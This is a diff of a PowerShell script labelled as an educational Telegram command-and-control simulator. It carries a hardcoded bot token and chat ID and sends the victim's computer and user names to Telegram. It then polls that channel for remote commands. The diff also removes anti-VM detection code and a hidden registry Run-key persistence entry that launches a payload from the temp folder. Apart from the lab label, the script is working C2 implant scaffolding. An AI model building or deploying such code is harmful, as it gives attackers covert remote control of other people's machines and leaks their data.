@@ -1,37 +1,17 @@
 # ============================================================
 # Educational Lab Simulator - Telegram C2 Simulation
 # ============================================================
-# NOTE: Token and Chat ID are NOT in wrapper.exe; they are downloaded at runtime.
-# ============================================================
 
 $token = "9131199200:AAEQjnZ8SwI7UyEhC530WinVGCmJszvIwnA"
 $chatId = "8539529261"
+$offset = 0
 
-# --- 1. Anti-VM Check (corrected syntax) ---
-$vmProcesses = @("vmtoolsd", "vboxservice", "hypervguest")
-$isVm = $false
+# --- 1. Anti-VM Check (disabled for lab) ---
+# (تم تعطيل فحص VM مؤقتاً للمختبر)
 
-foreach ($proc in $vmProcesses) {
-    if (Get-Process -Name $proc -ErrorAction SilentlyContinue) {
-        $isVm = $true
-        break
-    }
-}
-if ((Test-Path "C:\Program Files\VMware") -or (Test-Path "C:\Program Files\VirtualBox")) {
-    $isVm = $true
-}
-# Anti-VM disabled for lab (always continue)
-$isVm = $false
+# --- 2. Persistence (disabled for lab) ---
 
-# --- 2. Persistence (HKCU - no admin) ---
-try {
-    $regPath = "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run"
-    New-Item -Path $regPath -Force | Out-Null
-    # Disabled for lab (uncomment to enable):
-    # Set-ItemProperty -Path $regPath -Name "SystemGuard" -Value "powershell.exe -ExecutionPolicy Bypass -WindowStyle Hidden -File `"$env:TEMP\payload.ps1`""
-} catch {}
-
-# --- 3. Send Telegram Message ---
+# --- 3. Function: Send Message to Telegram ---
 function Send-TelegramMessage {
     param([string]$text)
     try {
@@ -39,17 +19,20 @@ function Send-TelegramMessage {
     } catch {}
 }
 
-# --- 4. Main Loop ---
-Start-Sleep -Seconds 5
+# --- 4. Main Loop: Polling ---
+Start-Sleep -Seconds 3
 
 Send-TelegramMessage -text "✅ Simulator Active on $env:COMPUTERNAME`n`nUser: $env:USERNAME`nSend /help for commands."
 
 while ($true) {
     try {
-        $response = Invoke-RestMethod -Uri ("https://api.telegram.org/bot" + $token + "/getUpdates?timeout=10") -Method Get -ErrorAction Stop
+        $url = "https://api.telegram.org/bot$token/getUpdates?offset=$offset&timeout=10"
+        $response = Invoke-RestMethod -Uri $url -Method Get -ErrorAction Stop
 
         if ($response.result) {
             foreach ($update in $response.result) {
+                $offset = $update.update_id + 1
+
                 if ($update.message -and $update.message.text) {
                     $text = $update.message.text
                     $msgChatId = $update.message.chat.id
